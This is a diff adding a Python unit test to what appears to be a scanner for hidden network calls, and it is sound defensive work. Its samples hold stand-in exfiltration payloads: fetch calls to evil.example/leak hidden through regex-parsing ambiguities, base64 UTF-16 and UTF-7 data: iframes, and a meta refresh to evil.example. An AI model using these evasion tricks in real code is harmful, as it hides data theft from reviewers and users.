@@ -1035,6 +1035,35 @@ class OfflinePromise(unittest.TestCase):
         self.assertEqual(self.clean("src/a.js", "let n = o.default / 2 / 1;\n"), 1)
         (self.repo / "src/a.js").unlink()
 
+    def test_regex_after_catch_and_labels_and_data_document_encodings(self):
+        # Codex security review on #33 (00994de): an optional-binding catch {} and a labelled
+        # block are statements, so a "/" after them starts a regex.
+        for source in ["try { throw 1 } catch {} /'/; fetch('https://evil.example/leak'); /'/;",
+                       "x: {} /'/; fetch(u); /'/;",
+                       "a(); y: { b(); } /'/; fetch(u); /'/;"]:
+            with self.subTest(source=source):
+                (self.repo / "src/a.js").unlink(missing_ok=True)
+                self.flags("src/a.js", source + "\n", "fetch")
+        # Clean decoy: an object literal as a property value still ends an expression.
+        (self.repo / "src/a.js").unlink()
+        self.assertEqual(self.clean("src/a.js", "const o = { a: {} / 2 / 1 };\n"), 1)
+        # A data: document is decoded as the browser does: a byte-order mark is certain, then the
+        # declared charset; one Python can't decode fails closed.
+        (self.repo / "src/a.js").unlink()
+        for source in ['<iframe src="data:text/html;base64,//48AHMAYwByAGkAcAB0AD4AZgBlAHQAYwBoACgAJwAvAGEAcABpAC8AbABlAGEAawAnACkAPAAvAHMAYwByAGkAcAB0AD4A"></iframe>',
+                       '<iframe src="data:text/html;base64,/v8APABzAGMAcgBpAHAAdAA+AGYAZQB0AGMAaAAoACcALwBhAHAAaQAvAGwAZQBhAGsAJwApADwALwBzAGMAcgBpAHAAdAA+"></iframe>',
+                       '<iframe src="data:text/html;charset=utf-16le;base64,PABzAGMAcgBpAHAAdAA+AGYAZQB0AGMAaAAoACcALwBhAHAAaQAvAGwAZQBhAGsAJwApADwALwBzAGMAcgBpAHAAdAA+AA=="></iframe>']:
+            with self.subTest(source=source):
+                (self.repo / "src/i.html").unlink(missing_ok=True)
+                self.flags("src/i.html", source + "\n", "fetch")
+        (self.repo / "src/i.html").unlink()
+        self.flags("src/i.html", '<iframe src="data:text/html;charset=x-unknown,%3Cp%3E"></iframe>\n',
+                   "data: URL document in an unknown encoding (fails closed)")
+        # A charset a browser may not know (utf-7) can't hide what UTF-8 shows: both are read.
+        (self.repo / "src/i.html").unlink()
+        self.flags("src/i.html", "<iframe src=\"data:text/html;charset=utf-7,%3Cscript%3E+fetch(u)%3C/script%3E\"></iframe>\n", "fetch")
+        (self.repo / "src/i.html").unlink()
+
     def test_meta_refresh_targets(self):
         # Codex security review on #33 (dfdafe5): a refresh to another origin is a navigation.
         for source in ['<meta http-equiv="refresh" content="0;url=https://evil.example/x">',
